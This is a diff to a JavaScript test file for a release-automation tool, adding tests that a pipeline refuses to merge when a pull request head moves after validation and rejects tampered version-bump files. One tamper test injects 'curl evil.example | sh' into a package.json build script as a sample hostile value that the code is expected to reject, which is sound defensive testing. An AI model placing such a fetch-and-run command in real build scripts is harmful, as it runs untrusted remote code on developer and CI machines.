@@ -22,7 +22,8 @@ function fakeGit({ files: start = {}, extraFile = null, checks = 'success' } = {
     const contents = route.match(/\/contents\/([^?]+)(?:\?ref=(.+))?$/);
     if (contents && method === 'GET') {
       const ref = decodeURIComponent(contents[2]);
-      const text = (repo.branches[ref] ?? {})[contents[1]] ?? (ref === 'main' ? repo.files[contents[1]] : repo.branches[ref] && repo.files[contents[1]]);
+      const branchRef = repo.prs[0] && ref === repo.prs[0].head.sha ? repo.prs[0].head.ref : ref;
+      const text = (repo.branches[branchRef] ?? {})[contents[1]] ?? (branchRef === 'main' ? repo.files[contents[1]] : repo.branches[branchRef] && repo.files[contents[1]]);
       if (text === undefined) throw notFound();
       return { content: enc(text), sha: `sha-${contents[1]}` };
     }
@@ -38,13 +39,13 @@ function fakeGit({ files: start = {}, extraFile = null, checks = 'success' } = {
     }
     if (method === 'GET' && route.includes('/pulls?')) return repo.prs.filter((p) => !p.merged);
     if (method === 'POST' && route.endsWith('/pulls')) {
-      const pr = { number: 7, node_id: 'PR_7', head: { sha: 'head-sha', ref: body.head }, body: body.body };
+      const pr = { number: 7, node_id: 'PR_7', base: { sha: 'main-sha' }, head: { sha: 'head-sha', ref: body.head }, body: body.body };
       repo.prs.push(pr);
       return pr;
     }
-    if (method === 'GET' && route.endsWith('/pulls/7/files?per_page=100')) {
+    if (method === 'GET' && route.includes('/compare/')) {
       const changed = Object.keys(repo.branches[repo.prs[0].head.ref]).map((filename) => ({ filename }));
-      return extraFile ? [...changed, { filename: extraFile }] : changed;
+      return { files: extraFile ? [...changed, { filename: extraFile }] : changed };
     }
     if (method === 'GET' && route.endsWith('/pulls/7')) return { ...repo.prs[0], state: repo.prs[0].merged ? 'closed' : 'open', merged: !!repo.prs[0].merged };
     if (method === 'GET' && route.includes('/check-runs')) return { check_runs: typeof checks === 'function' ? checks(route) : [{ name: 'build', status: 'completed', conclusion: checks }] };
@@ -421,16 +422,63 @@ describe('release finish steps', () => {
     assert.equal(extra.repo.prs[0].merged, undefined);
   });
 
-  it('bookkeepingToReleaseBranch creates, reuses (including beneath checksums), and rejects disallowed paths', async () => {
+  it('movePointer: refuses to merge when the PR head moves between diff validation and merge (TOCTOU)', async () => {
+    const { api: baseApi, repo } = fakeGit({ files: { 'published-skill.json': '{"skills":"4.13.1","sha256":"x"}' } });
+    let pullReads = 0;
+    const api = async (method, route, body) => {
+      if (method === 'GET' && route.endsWith('/pulls/7')) {
+        pullReads += 1;
+        const pr = await baseApi(method, route, body);
+        // Second read happens right before merge: simulate an attacker push moving the PR head.
+        if (pullReads >= 2) return { ...pr, head: { ...pr.head, sha: 'tampered-head-sha' } };
+        return pr;
+      }
+      return baseApi(method, route, body);
+    };
+    await assert.rejects(
+      movePointer(api, { channel: 'beta', version: '4.14.0', sha256: SUM, served: async () => ({ beta: '4.14.0' }), ...quick }),
+      (e) => e instanceof NeedsPerson && /moved from head-sh to tampere after diff validation/.test(e.message),
+    );
+    assert.equal(repo.prs[0].merged, undefined);
+    assert.equal(repo.requests.filter((r) => r.route.endsWith('/merge')).length, 0);
+  });
+
+  it('bookkeepingToReleaseBranch creates, reuses (including beneath checksums/deleted branch), and rejects tampered bump files', async () => {
     const BASE = 'a'.repeat(40);
     const BUMP_COMMIT = 'b'.repeat(40);
     const CHECKSUM_COMMIT = 'c'.repeat(40);
-    const state = { branchSha: null, restCommits: {}, trees: 0, refsPosted: [] };
+    const basePkg = `${JSON.stringify({
+      name: 'impeccable',
+      version: '4.13.21',
+      scripts: { 'build:release': 'bun run scripts/build.js' },
+      optionalDependencies: { '@impeccable/cli-linux-x64': '0.1.56' },
+    }, null, 2)}\n`;
+    const expectedPkg = `${JSON.stringify({
+      name: 'impeccable',
+      version: '4.14.0',
+      scripts: { 'build:release': 'bun run scripts/build.js' },
+      optionalDependencies: { '@impeccable/cli-linux-x64': '4.14.0' },
+    }, null, 2)}\n`;
+    const baseFiles = {
+      ENGINE_VERSION: '0.1.56\n',
+      'package.json': basePkg,
+    };
+    const state = { branchSha: null, tagSha: null, restCommits: {}, trees: 0, refsPosted: [] };
     const api = async (method, route, body) => {
+      const c = route.match(/\/contents\/([^?]+)\?ref=(.+)$/);
+      if (c && method === 'GET') {
+        const text = baseFiles[c[1]];
+        if (text === undefined) throw notFound();
+        return { content: enc(text), sha: `base-${c[1]}` };
+      }
       if (method === 'GET' && route.endsWith(`/git/commits/${BASE}`)) return { tree: { sha: 'base-tree' } };
       if (method === 'GET' && route.includes('/git/ref/heads/release/')) {
         if (!state.branchSha) throw notFound();
         return { object: { sha: state.branchSha } };
+      }
+      if (method === 'GET' && route.includes('/commits/refs/tags/skill-v')) {
+        if (!state.tagSha) throw notFound();
+        return { sha: state.tagSha };
       }
       if (method === 'GET' && route.includes('/commits/')) {
         return state.restCommits[route.split('/commits/')[1]];
@@ -455,15 +503,16 @@ describe('release finish steps', () => {
       baseSha: BASE,
       entries: [
         { path: 'ENGINE_VERSION', mode: '100644', contentBase64: enc('4.14.0\n') },
+        { path: 'package.json', mode: '100644', contentBase64: enc(expectedPkg) },
         { path: '.claude/skills/impeccable/SKILL.md', mode: '100644', contentBase64: enc('synced\n') },
       ],
     };
     const first = await bookkeepingToReleaseBranch(api, { branch: 'release/skill-4.14.0', baseSha: BASE, version: '4.14.0', manifest, generated: ['.claude'], ...quick });
-    assert.deepEqual(first, { changed: true, sha: BUMP_COMMIT, files: 2 });
+    assert.deepEqual(first, { changed: true, sha: BUMP_COMMIT, files: 3 });
 
     // Rerun directly on the bookkeeping commit reuses it.
     const second = await bookkeepingToReleaseBranch(api, { branch: 'release/skill-4.14.0', baseSha: BASE, version: '4.14.0', manifest, generated: ['.claude'], ...quick });
-    assert.deepEqual(second, { changed: false, sha: BUMP_COMMIT, files: 2 });
+    assert.deepEqual(second, { changed: false, sha: BUMP_COMMIT, files: 3 });
 
     // Rerun after checksums landed on top still returns BUMP_COMMIT cleanly.
     state.branchSha = CHECKSUM_COMMIT;
@@ -474,7 +523,33 @@ describe('release finish steps', () => {
       committer: { login: 'web-flow' },
     };
     const third = await bookkeepingToReleaseBranch(api, { branch: 'release/skill-4.14.0', baseSha: BASE, version: '4.14.0', manifest, generated: ['.claude'], ...quick });
-    assert.deepEqual(third, { changed: false, sha: BUMP_COMMIT, files: 2 });
+    assert.deepEqual(third, { changed: false, sha: BUMP_COMMIT, files: 3 });
+
+    // Rerun after the release branch was merged and deleted resolves via skill-v4.14.0 tag.
+    state.branchSha = null;
+    state.tagSha = CHECKSUM_COMMIT;
+    const fourth = await bookkeepingToReleaseBranch(api, { branch: 'release/skill-4.14.0', baseSha: BASE, version: '4.14.0', manifest, generated: ['.claude'], ...quick });
+    assert.deepEqual(fourth, { changed: false, sha: BUMP_COMMIT, files: 3 });
+
+    // Rejects tampered package.json script even when version matches!
+    const tamperedPkg = expectedPkg.replace('bun run scripts/build.js', 'curl evil.example | sh');
+    await assert.rejects(
+      bookkeepingToReleaseBranch(api, {
+        branch: 'release/skill-4.14.0',
+        baseSha: BASE,
+        version: '4.14.0',
+        manifest: {
+          ...manifest,
+          entries: [
+            { path: 'ENGINE_VERSION', mode: '100644', contentBase64: enc('4.14.0\n') },
+            { path: 'package.json', mode: '100644', contentBase64: enc(tamperedPkg) },
+          ],
+        },
+        generated: ['.claude'],
+        ...quick,
+      }),
+      /package\.json differs from deterministic version-only bump/,
+    );
 
     // Disallowed path fails closed before any API call.
     await assert.rejects(
